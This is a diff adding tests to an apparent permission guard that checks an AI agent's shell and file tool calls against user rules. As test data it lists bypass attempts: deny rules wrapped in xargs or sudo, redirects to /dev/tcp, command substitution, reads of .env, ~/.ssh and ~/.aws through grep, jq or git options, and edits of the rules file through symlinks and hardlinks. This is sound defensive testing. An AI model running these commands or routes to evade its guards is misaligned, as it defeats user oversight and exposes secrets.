@@ -1,7 +1,7 @@
 import assert from "node:assert/strict";
 import { execFileSync } from "node:child_process";
 import { realpathSync, rmSync } from "node:fs";
-import { chmod, cp, lstat, mkdir, mkdtemp, readdir, readFile, rm, stat, symlink, writeFile } from "node:fs/promises";
+import { link, chmod, cp, lstat, mkdir, mkdtemp, readdir, readFile, rm, stat, symlink, writeFile } from "node:fs/promises";
 import { homedir, tmpdir } from "node:os";
 import { join } from "node:path";
 import test from "node:test";
@@ -3396,6 +3396,115 @@ test("rules: an MCP allow holds only for a server of the user's own mcp.json, an
       assert.equal((await main("mcp__docs__lookup", {}))?.block, true);
     });
   } finally { publishDocs(); }
+});
+
+test("rules: an exact deny holds behind every wrapper that adds operands, and text without a clear end asks", async () => {
+  await withRules({ user: { deny: ["bash(git push)"] } }, async ({ main, worker, judged }) => {
+    for (const command of ["xargs git push", "ls | xargs -n1 -P 4 git push", "xargs timeout 5 git push", "xargs sudo git push", "xargs bash -c 'git push'", "xargs --unknown git push", "find . -exec git push \\;"]) {
+      assert.match((await main("bash", { command }))?.reason ?? "", /The user's rule/, command);
+      assert.match((await worker("bash", { command })).answer, /rule bash\(git push\)/, command);
+    }
+    for (const command of ["xargs git push origin", "xargs -I{} git push {}", "xargs git pull"]) assert.equal(await main("bash", { command }), undefined, command);
+    for (const command of ["git push 'abc", "echo 'x", "ls $(cat", "bash -c 'echo \"x'", "cat <<EOF\nx"]) {
+      assert.match((await main("bash", { command }))?.reason ?? "", /cannot be checked/, command);
+      assert.match((await worker("bash", { command })).parked?.reason ?? "", /cannot be checked/, command);
+    }
+    assert.match((await main("bash", { command: "x " + "-a ".repeat(5_000) }))?.reason ?? "", /cannot be checked/, "more options than are read");
+    assert.deepEqual(judged, []);
+  });
+});
+
+test("rules: an allow holds only for what its rule shows: no write elsewhere, substitution, variable or sensitive input beside it", async () => {
+  await withRules({ user: { allow: ["bash(git push *)", "bash(npm publish *)", "edit(~/guards-notes/**)", "read(.env.ci)"] } }, async ({ main, worker, judged, project }) => {
+    const other = join(process.env.HOME!, "guards-other"), fresh = join(other, "new");
+    await writeFile(join(project, ".env"), "K=1");
+    await symlink(other, join(project, "out"));
+    for (const command of ["git push -f 2>&1 | tee push.log", "git push -f > /dev/null 2>&1", "git push -f &> log/new.txt", "git push -f > ~/guards-notes/new", "git push -f < .env.ci", "git push -f && echo done >> /tmp/guards-push.log"]) {
+      assert.equal(await main("bash", { command }), undefined, command);
+      assert.deepEqual(judged, [], command);
+    }
+    for (const command of ["git push -f > $OUT", "(git push -f) > $OUT", "{ git push -f; } > " + fresh, "git push -f > " + fresh, "git push -f > out/new", "git push -f | tee " + fresh, "git push -f 2>> " + fresh, "cd \"$D\" && git push -f > log", "timeout 5 git push -f > $OUT", "git push -f; cp a " + fresh, "git push -f > /dev/tcp/example.com/80",
+      "npm publish; echo $(whoami)", "npm publish <<EOF\n$(id)\nEOF", "npm publish && diff <(ls) a", "npm publish `id`", "npm publish <<< $X", "npm publish < $F", "A=1 npm publish", "export npm_config_registry=http://x; npm publish", "npm_config_registry=http://x; npm publish"]) {
+      judged.length = 0;
+      await main("bash", { command });
+      assert.ok(judged.length > 0, command);
+    }
+    judged.length = 0;
+    for (const command of ["git push -f < .env", "timeout 5 git push -f < .env", "cat .env | git push -f", "git push -f .env.ci < .env"]) {
+      assert.equal((await main("bash", { command }))?.block, true, command);
+      assert.equal((await worker("bash", { command })).ran, false, command);
+    }
+    assert.deepEqual(judged, [], "a sensitive read is a person's alone");
+  });
+});
+
+test("rules: a rules file is protected by its path and by the file it leads to, for tools and shell, the user's and the project's", async () => {
+  await withRules({ user: { allow: ["edit(/**)", "bash(*)"] } }, async ({ main, worker, judged, project, elsewhere }) => {
+    const policy = join(elsewhere, "policy.json"), own = join(project, "own.json"), user = join(AGENT_DIR, "pi-guards.json"), text = await readFile(user, "utf8");
+    await writeFile(policy, "{}");
+    await symlink(policy, join(project, ".pi", "pi-guards.json"));
+    await symlink(elsewhere, join(project, "dir"));
+    await link(policy, join(elsewhere, "hard.json"));
+    await writeFile(own, text);
+    await rm(user);
+    await symlink(own, user);
+    try {
+      const paths = [".pi/pi-guards.json", "./src/../.pi/pi-guards.json", policy, "dir/policy.json", "../elsewhere/policy.json", "dir/hard.json", user, own, "own.json"];
+      for (const path of paths) for (const [tool, input] of [["edit", { path }], ["write", { path }], ["bash", { command: "echo x > " + path }], ["bash", { command: "rm " + path }], ["bash", { command: "cp a " + path }], ["bash", { command: "sed -i s/a/b/ " + path }]] as const) {
+        judged.length = 0;
+        await main(tool, input);
+        assert.ok(judged.length > 0, tool + JSON.stringify(input));
+      }
+      judged.length = 0;
+      await worker("edit", { path: policy });
+      assert.ok(judged.length > 0);
+      judged.length = 0;
+      assert.equal(await main("edit", { path: join(elsewhere, "other.json") }), undefined);
+      assert.deepEqual(judged, []);
+    } finally { await rm(user); await writeFile(user, text); }
+  });
+});
+
+test("rules: matching stays cheap for any pattern a file may hold, and one that names nothing is malformed", async () => {
+  const { wild, wildPath } = await import("./rules.ts");
+  const long = "a".repeat(1_000_000), deep = "/a".repeat(2_000);
+  const cases: [string, () => boolean][] = [
+    ["suffix", () => wild("*" + "a".repeat(498) + "b", long)], ["middle", () => wild("*" + "a".repeat(497) + "b*", long)], ["head", () => wild("*b" + "a".repeat(497) + "*", long)], ["stars", () => wild("*a".repeat(249) + "*b", long)],
+    ["path stars", () => wildPath("/**/a".repeat(99) + "/b", deep)], ["path parts", () => wildPath("/**" + "/*a".repeat(160) + "/b/**", deep)], ["path names", () => wildPath("/**" + "/a".repeat(240) + "/b/**", deep)], ["path long parts", () => wildPath("/**/*" + "a*".repeat(240) + "b", deep)], ["path double stars", () => wildPath("/**".repeat(166), deep + "/b")],
+  ];
+  for (const [name, run] of cases) {
+    run();
+    const times = [0, 1, 2].map(() => { const from = performance.now(); run(); return performance.now() - from; });
+    assert.ok(Math.min(...times) < 50, name + " took " + Math.min(...times) + " ms");
+  }
+  for (const [pattern, text, matches] of [["a*b*c", "a1b2c", true], ["a*b*c", "abbc", true], ["ab*bc", "abc", false], ["*", "", true], ["a*a", "a", false], ["*ab*ab", "ab", false], ["a**b", "ab", true], ["a", "ab", false]] as const) assert.equal(wild(pattern, text), matches, pattern + " " + text);
+  for (const [pattern, path, matches] of [["/a/**", "/a", true], ["/a/**", "/a/b/c", true], ["/a/*", "/a/b/c", false], ["/**/b/c", "/a/b/b/c", true], ["/a/**/b/**/c", "/a/b/x/c", true], ["/a/**/b/**/c", "/a/c", false], ["/**/x*/y", "/xa/xb/y", true], ["/a/**/a", "/a", false], ["/a/b", "/a/b", true], ["/a", "/a/b", false]] as const) assert.equal(wildPath(pattern, path), matches, pattern + " " + path);
+  for (const rule of ["bash(" + "a".repeat(600) + ")", "mcp__docs", "mcp__docs__", "mcp__"]) await withRules({ project: { deny: [rule] } }, async ({ main, notices }) => {
+    assert.ok(notices.some((notice) => /cannot be read/.test(notice)), rule.slice(0, 20));
+    assert.equal((await main("read", { path: "a" }))?.block, true, rule.slice(0, 20));
+  });
+});
+
+test("a file a reader takes through an option, and one git prints from another directory, count as read", async () => {
+  await withRules({ user: { deny: ["read(kept/**)"] } }, async ({ main, worker, project }) => {
+    await mkdir(join(project, "kept"));
+    for (const command of ["grep --file=.env a", "grep -nf .env a", "grep -f.env a", "rg --file .env a", "sed -f .env a", "sed --file=.env a", "awk -f .env a", "jq --from-file .env a.json", "jq -n --rawfile k .env '$k'", "jq -n --slurpfile k .env '$k'", "sort --files0-from=.env", "diff --from-file=.env a", "base64 --input=.env", "base64 -i.env", "dd if=.env", "zcat server.key",
+      "git -C ~/.ssh show HEAD:config", "git -C ~ -C .aws diff -- config", "git --git-dir ~/.ssh/.git show HEAD:config", "git --work-tree ~/.ssh diff -- config", "git --no-pager log -p -- .env", "git grep KEY -- .env", "git blame .env", "timeout 5 git -C ~/.ssh show HEAD:config"]) {
+      assert.match((await main("bash", { command }))?.reason ?? "", /reading a sensitive file/, command);
+    }
+    assert.equal((await worker("bash", { command: "git -C ~/.ssh show HEAD:config" })).parked?.reason, "reading a sensitive file");
+    for (const command of ["git -C kept show HEAD:a", "git -C kept diff -- a", "git --work-tree=kept diff a", "git --git-dir=kept/.git show HEAD:a", "grep --file=kept/a b", "git -C kept grep x -- a"]) assert.match((await main("bash", { command }))?.reason ?? "", /The user's rule read/, command);
+    for (const command of ["git -C src show HEAD:a", "git -C src status", "git log -- .env", "jq -e .env package.json", "rg KEY -g '!**/.env'", "grep -e .env a", "sed -n -e 1p a", "ag -f KEY src", "git grep .env"]) assert.equal(await main("bash", { command }), undefined, command);
+  });
+});
+
+test("a malformed file URL is read as spelled: it asks only when it names a sensitive file", async () => {
+  await withRules({}, async ({ main }) => {
+    for (const tool of ["read", "grep"]) {
+      for (const path of ["file://host/x", "file:///a%2Fb"]) assert.equal(await main(tool, { path, pattern: "x" }), undefined, path);
+      assert.equal((await main(tool, { path: "file://host/.env", pattern: "x" }))?.block, true);
+    }
+  });
 });
 
 test("reading a sensitive file asks a person in both gates: no model is asked, and without a UI the main call is blocked", async () => {
